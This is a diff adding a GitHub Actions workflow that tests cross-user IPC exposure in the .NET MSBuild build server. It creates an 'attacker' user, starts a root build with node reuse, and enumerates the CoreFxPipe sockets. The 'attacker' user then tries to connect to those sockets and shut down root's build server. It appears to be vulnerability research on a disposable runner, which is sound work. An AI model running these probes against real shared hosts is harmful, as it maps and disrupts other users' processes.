@@ -1,0 +1,60 @@
+name: Linux build server IPC cross-user recon
+on:
+  push:
+    branches:
+      - 'apex-l29-ipc*'
+
+jobs:
+  ipc:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Setup
+        shell: bash
+        run: |
+          set -x
+          sudo -n useradd -m -s /bin/bash attacker || true
+          id
+          dotnet --version
+      - name: Start root build with server/node reuse
+        shell: bash
+        run: |
+          set +e
+          sudo -n -H mkdir -p /root/ipcwork
+          timeout -k 5 120 sudo -n -H sh -c 'export DOTNET_CLI_TELEMETRY_OPTOUT=1 DOTNET_NOLOGO=1 MSBUILDUSESERVER=1 DOTNET_CLI_USE_MSBUILD_SERVER=1; cd /root/ipcwork && dotnet new console -n P --force >/dev/null 2>&1 && cd P && dotnet build -c Release /nodeReuse:true >/tmp/root-build.log 2>&1; echo BUILD_RC=$?'
+          echo '--- /tmp named-pipe sockets & dotnet state (root view) ---'
+          sudo -n find /tmp -maxdepth 2 \( -name 'CoreFxPipe*' -o -name '.dotnet' -o -name 'dotnet-*' -o -name 'MSBuild*' \) -printf '%M|%u|%g|%p\n' 2>/dev/null | head -40
+          echo '--- .dotnet tree ---'
+          sudo -n find /tmp/.dotnet -maxdepth 4 -printf '%M|%u|%g|%s|%p\n' 2>/dev/null | head -40
+          echo '--- running dotnet/MSBuild processes ---'
+          ps -eo pid,user,comm,args | grep -Ei 'dotnet|MSBuild' | grep -v grep | head -20
+      - name: Attacker probes
+        shell: bash
+        run: |
+          set +e
+          echo '--- attacker view of /tmp pipes ---'
+          sudo -n -u attacker sh -c 'ls -la /tmp/CoreFxPipe* 2>&1; ls -la /tmp/.dotnet 2>&1'
+          echo '--- attacker connect attempt to each CoreFxPipe socket ---'
+          sudo -n -u attacker python3 - <<'PY'
+          import glob, socket, os
+          for path in glob.glob('/tmp/CoreFxPipe*'):
+              s = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+              s.settimeout(2)
+              try:
+                  s.connect(path)
+                  print("CONNECT_OK", path)
+                  try:
+                      s.sendall(b'PROBE')
+                      print("SEND_OK", path)
+                      data = s.recv(64)
+                      print("RECV", path, data[:32])
+                  except Exception as e:
+                      print("IO_FAIL", path, type(e).__name__, str(e)[:80])
+              except Exception as e:
+                  print("CONNECT_FAIL", path, type(e).__name__, str(e)[:80])
+              finally:
+                  s.close()
+          PY
+          echo '--- attacker dotnet build-server shutdown ---'
+          sudo -n -u attacker -H sh -c 'export DOTNET_CLI_TELEMETRY_OPTOUT=1 DOTNET_NOLOGO=1; timeout -k 3 30 dotnet build-server shutdown; echo SHUTDOWN_RC=$?'
+          echo '--- after attacker shutdown: root server processes ---'
+          ps -eo pid,user,comm,args | grep -Ei 'MSBuild|dotnet' | grep -v grep | head -10
